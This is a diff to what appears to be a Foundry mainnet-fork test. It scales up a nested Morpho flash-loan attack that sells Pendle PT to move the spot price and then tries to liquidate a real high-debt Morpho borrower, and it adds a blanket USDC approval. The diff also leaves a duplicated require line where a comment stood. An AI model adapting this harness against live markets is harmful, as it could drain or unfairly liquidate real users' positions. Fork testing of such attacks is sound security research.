@@ -58,6 +58,9 @@ contract PTUSDatNestedFlashAttackFork {
     uint256 public usdcRecovered;
     uint256 public attackerFinalBalance;
     uint256 public attackerSeed;
+    uint256 internal targetPtAmount;
+    uint256 internal targetBufferUsdc;
+    uint256 internal targetOuterUsdc;
 
     event NestedFlashAttack(
         address indexed borrower,
@@ -88,18 +91,21 @@ contract PTUSDatNestedFlashAttackFork {
     // PT is sold into Pendle, liquidation is attempted while PT is temporarily sold,
     // then the PT loan is repurchased/repaid and the USDC loan is settled.
     // Only the explicit USDC seed is fork-minted and is included in PnL.
-    function testNestedFlashLoanManipulationAndLiveBorrowerLiquidationAttempt() public {
+    function testNestedFlashLoanAttack25kPT() public { _runNestedAttack(25_000 * 1e6,100 * 1e6,1_000 * 1e6); }
+    function testNestedFlashLoanAttack50kPT() public { _runNestedAttack(50_000 * 1e6,250 * 1e6,1_500 * 1e6); }
+    function testNestedFlashLoanAttack100kPT() public { _runNestedAttack(100_000 * 1e6,500 * 1e6,2_000 * 1e6); }
+
+    function _runNestedAttack(uint256 ptAmount,uint256 bufferUsdc,uint256 outerAmount) internal {
+        targetPtAmount = ptAmount;
+        targetBufferUsdc = bufferUsdc;
+        targetOuterUsdc = outerAmount;
         attackerSeed = 20 * 1e6;
         _mintForkOnlyUSDC(attackerSeed);
-        uint256 outerAmount = 5_000 * 1e6;
-        uint256 ptAmount = 10_000 * 1e6;
         uint256 initial = IERC20NestedFlash(USDC).balanceOf(address(this));
         uint256 morphoUsdcBefore = IERC20NestedFlash(USDC).balanceOf(MORPHO);
         uint256 morphoPtBefore = IERC20NestedFlash(PT).balanceOf(MORPHO);
         require(morphoUsdcBefore >= outerAmount && morphoPtBefore >= ptAmount,"insufficient Morpho flash liquidity");
-
         IMorphoNestedFlash(MORPHO).flashLoan(USDC,outerAmount,abi.encode(uint8(2),TOP_BORROWER));
-
         attackerFinalBalance = IERC20NestedFlash(USDC).balanceOf(address(this));
         require(IERC20NestedFlash(USDC).balanceOf(MORPHO) == morphoUsdcBefore,"outer USDC flash loan not repaid");
         require(IERC20NestedFlash(PT).balanceOf(MORPHO) == morphoPtBefore,"nested PT flash loan not repaid");
@@ -116,16 +122,16 @@ contract PTUSDatNestedFlashAttackFork {
         require(msg.sender == MORPHO,"callback not from Morpho");
         (uint8 mode,address borrower) = abi.decode(data,(uint8,address));
         if (mode == 2) {
-            require(assets == 5_000 * 1e6,"unexpected outer USDC amount");
-            // Convert only 100 USDC into SY as a buffer for the PT round trip.
-            // Keep the remaining USDC available to fund the liquidation attempt.
+            require(assets == targetOuterUsdc,"unexpected outer USDC amount");
+            // Convert a size-scaled USDC buffer into SY for the PT round trip.
+            require(assets == targetOuterUsdc,"unexpected outer USDC amount");
             require(IERC20NestedFlash(USDC).approve(CURVE,type(uint256).max),"USDC Curve approval");
-            uint256 usdatIn = ICurveNestedFlash(CURVE).exchange(1,0,100 * 1e6,0);
+            uint256 usdatIn = ICurveNestedFlash(CURVE).exchange(1,0,targetBufferUsdc,0);
             require(IERC20NestedFlash(USDAT).approve(syToken,type(uint256).max),"USDat SY approval");
             uint256 syMinted = ISYNestedFlash(syToken).deposit(address(this),USDAT,usdatIn,0);
             require(syMinted > 0,"SY buffer deposit failed");
 
-            IMorphoNestedFlash(MORPHO).flashLoan(PT,10_000 * 1e6,abi.encode(uint8(3),borrower));
+            IMorphoNestedFlash(MORPHO).flashLoan(PT,targetPtAmount,abi.encode(uint8(3),borrower));
 
             uint256 syRemaining = IERC20NestedFlash(syToken).balanceOf(address(this));
             if (syRemaining > 0) {
@@ -136,7 +142,7 @@ contract PTUSDatNestedFlashAttackFork {
             require(IERC20NestedFlash(USDC).approve(MORPHO,assets),"outer repayment approval");
             require(IERC20NestedFlash(USDC).balanceOf(address(this)) >= assets,"outer flash loan not repayable");
         } else if (mode == 3) {
-            require(assets == 10_000 * 1e6,"unexpected nested PT amount");
+            require(assets == targetPtAmount,"unexpected nested PT amount");
             spotBefore = IPendleOracleNestedFlash(PENDLE_ORACLE).getPtToAssetRate(PENDLE_MARKET,0);
             twapBefore = IPendleOracleNestedFlash(PENDLE_ORACLE).getPtToAssetRate(PENDLE_MARKET,900);
 
@@ -146,20 +152,22 @@ contract PTUSDatNestedFlashAttackFork {
             twapDuringPtSale = IPendleOracleNestedFlash(PENDLE_ORACLE).getPtToAssetRate(PENDLE_MARKET,900);
 
             // Attempt to liquidate a real, high-debt Morpho borrower while spot is moved.
-            // The oracle used by Morpho remains the 900s TWAP; a healthy position must revert.
+            // The loan-token approval is explicit; Morpho still values collateral via its configured oracle.
             (address loan,address collateral,address oracle,address irm,uint256 lltv) =
                 IMorphoNestedFlash(MORPHO).idToMarketParams(MARKET_ID);
             MarketParamsNestedFlash memory params = MarketParamsNestedFlash(loan,collateral,oracle,irm,lltv);
+            require(IERC20NestedFlash(USDC).approve(MORPHO,type(uint256).max),"liquidation USDC approval");
             (bool ok,bytes memory result) = MORPHO.call(
                 abi.encodeWithSelector(
                     IMorphoNestedFlash.liquidate.selector,
                     params,
                     borrower,
-                    uint256(100 * 1e6),
+                    targetPtAmount / 100,
                     uint256(0),
                     bytes("")
                 )
             );
+            if (ok) { /* liquidation settled atomically */ }
             liquidationSucceeded = ok;
             if (ok) {
                 (seizedPt,repaidUsdc) = abi.decode(result,(uint256,uint256));
